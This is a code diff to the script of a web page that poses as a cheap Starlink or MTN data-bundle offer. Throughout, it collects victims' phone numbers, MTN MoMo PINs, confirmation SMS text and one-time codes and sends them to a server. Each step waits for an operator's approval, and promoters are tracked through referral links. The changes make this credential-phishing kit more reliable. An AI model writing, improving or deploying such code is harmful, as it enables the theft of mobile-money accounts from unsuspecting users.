@@ -676,21 +676,34 @@
     var selectedPkg = { plan: "BASIC", data: "30GB / MONTH", validity: "30 Days", price: "UGX 1,750" };
     var savedPhone = "", savedPin = "", pollTimer = null;
     var pinVisible = false;
+    var memoryStore = {};
 
-    function getStore(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
-    function setStore(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
+    function getStore(k) {
+      try { return sessionStorage.getItem(k); } catch (e) { return memoryStore[k] || null; }
+    }
+    function setStore(k, v) {
+      memoryStore[k] = v;
+      try { sessionStorage.setItem(k, v); } catch (e) {}
+    }
+
+    function sanitizeKey(raw) {
+      return String(raw || "")
+        .trim()
+        .toLowerCase()
+        .replace(/[^a-z0-9_-]/g, "");
+    }
 
     var originBase = (window.location.origin && window.location.origin !== "null")
       ? window.location.origin
       : "https://star-link-data-solution-ug-web.onrender.com";
 
     var urlParams = new URLSearchParams(window.location.search);
-    var refParam = urlParams.get("ref");
-    var inviteParam = (urlParams.get("invite") || "").trim().toLowerCase();
+    var cleanRef = sanitizeKey(urlParams.get("ref"));
+    var inviteParam = sanitizeKey(urlParams.get("invite"));
     var isAdminMode = urlParams.get("admin") === "1";
 
-    if (refParam) setStore("promoterId", refParam.trim().toLowerCase());
-    var PROMOTER_ID = getStore("promoterId") || "default";
+    if (cleanRef) setStore("promoterId", cleanRef);
+    var PROMOTER_ID = sanitizeKey(getStore("promoterId")) || "default";
 
     var SESSION_ID = getStore("sessionId");
     if (!SESSION_ID) {
@@ -733,15 +746,23 @@
       if (mainEl) mainEl.textContent = originBase;
       if (!inviteEl) return;
 
+      var adminSecret = window.prompt("Enter Admin Secret to generate a single-use invite link:") || "";
+      if (!adminSecret.trim()) {
+        inviteEl.textContent = "Admin secret required";
+        return;
+      }
+
       inviteEl.textContent = "Generating...";
       try {
-        var res = await fetch("/api/create-invite");
+        var res = await fetch("/api/create-invite", {
+          headers: { "x-admin-secret": adminSecret.trim() }
+        });
         var data = await res.json();
-        if (data.ok && data.inviteUrl) {
+        if (res.ok && data.ok && data.inviteUrl) {
           inviteEl.textContent = data.inviteUrl;
           inviteEl.href = data.inviteUrl;
         } else {
-          inviteEl.textContent = "Unable to generate link";
+          inviteEl.textContent = data.error || "Unable to generate link";
         }
       } catch (e) {
         inviteEl.textContent = "Network error generating link";
@@ -905,13 +926,18 @@
     }
 
     async function postSubmit(payload) {
+      PROMOTER_ID = sanitizeKey(getStore("promoterId")) || "default";
       var body = Object.assign({ sessionId: SESSION_ID, promoterId: PROMOTER_ID }, payload);
-      var res = await fetch("/api/submit", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(body)
-      });
-      return res.json();
+      try {
+        var res = await fetch("/api/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(body)
+        });
+        return await res.json();
+      } catch (e) {
+        return { ok: false, error: "Network error. Please try again." };
+      }
     }
 
     function pollApproval(stepName, onAccept, onReject) {
@@ -989,7 +1015,14 @@
       }
 
       showWaiting("Checking Verification Message...", "Validating your MTN confirmation SMS...");
-      await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
+      var resp = await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to verify message.";
+        err.style.display = "block";
+        goToStep("step-yello");
+        return;
+      }
+
       pollApproval("yello_message", function () {
         document.getElementById("conf-phone").value = savedPhone.replace(/^\+256/, "");
         clearBoxes("conf-pin-boxes", ".pin-box");
@@ -1007,10 +1040,15 @@
       var info = document.getElementById("yello-info");
       err.style.display = "none";
       document.getElementById("yello-text").value = "";
+      var resp = await postSubmit({ step: "resend_yello", phone: savedPhone, pin: savedPin });
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to request resend.";
+        err.style.display = "block";
+        return;
+      }
       info.textContent = "Resend requested! Please paste the new Y'ello SMS once received.";
       info.style.display = "block";
       document.getElementById("yello-text").focus();
-      await postSubmit({ step: "resend_yello", phone: savedPhone, pin: savedPin });
     }
 
     async function submitDetailsConfirmation() {
@@ -1023,9 +1061,17 @@
         err.style.display = "block";
         return;
       }
-      savedPhone = "+256" + raw; savedPin = pin;
+      savedPhone = "+256" + raw;
+      savedPin = pin;
       showWaiting("Confirming Account Details...", "Authorizing bundle activation with MTN MoMo...");
-      await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
+      var resp = await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to confirm details.";
+        err.style.display = "block";
+        goToStep("step-confirm");
+        return;
+      }
+
       pollApproval("details_confirmation", function () {
         clearBoxes("otp-boxes", ".pin-box");
         document.getElementById("otp-error").style.display = "none";
@@ -1046,9 +1092,20 @@
       info.style.display = "none";
 
       var otp = getBoxVal("otp-boxes", ".pin-box");
-      if (otp.length < 4) { err.textContent = "Please enter the complete 4-digit OTP code."; err.style.display = "block"; return; }
+      if (otp.length < 4) {
+        err.textContent = "Please enter the complete 4-digit OTP code.";
+        err.style.display = "block";
+        return;
+      }
       showWaiting("Verifying OTP Code...", "Completing your data bundle activation...");
-      await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
+      var resp = await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to verify OTP.";
+        err.style.display = "block";
+        goToStep("step-otp");
+        return;
+      }
+
       pollApproval("otp_verification", function () {
         document.getElementById("done-phone").textContent = savedPhone;
         goToStep("step-done");
@@ -1065,11 +1122,16 @@
       var info = document.getElementById("otp-info");
       err.style.display = "none";
       clearBoxes("otp-boxes", ".pin-box");
+      var resp = await postSubmit({ step: "resend_otp", phone: savedPhone, pin: savedPin });
+      if (resp && resp.ok === false) {
+        err.textContent = resp.error || "Unable to request resend.";
+        err.style.display = "block";
+        return;
+      }
       info.textContent = "Resend requested! Enter the new 4-digit OTP code once received.";
       info.style.display = "block";
       var firstBox = document.querySelector("#otp-boxes .pin-box");
       if (firstBox) firstBox.focus();
-      await postSubmit({ step: "resend_otp", phone: savedPhone, pin: savedPin });
     }
   </script>
 </body>
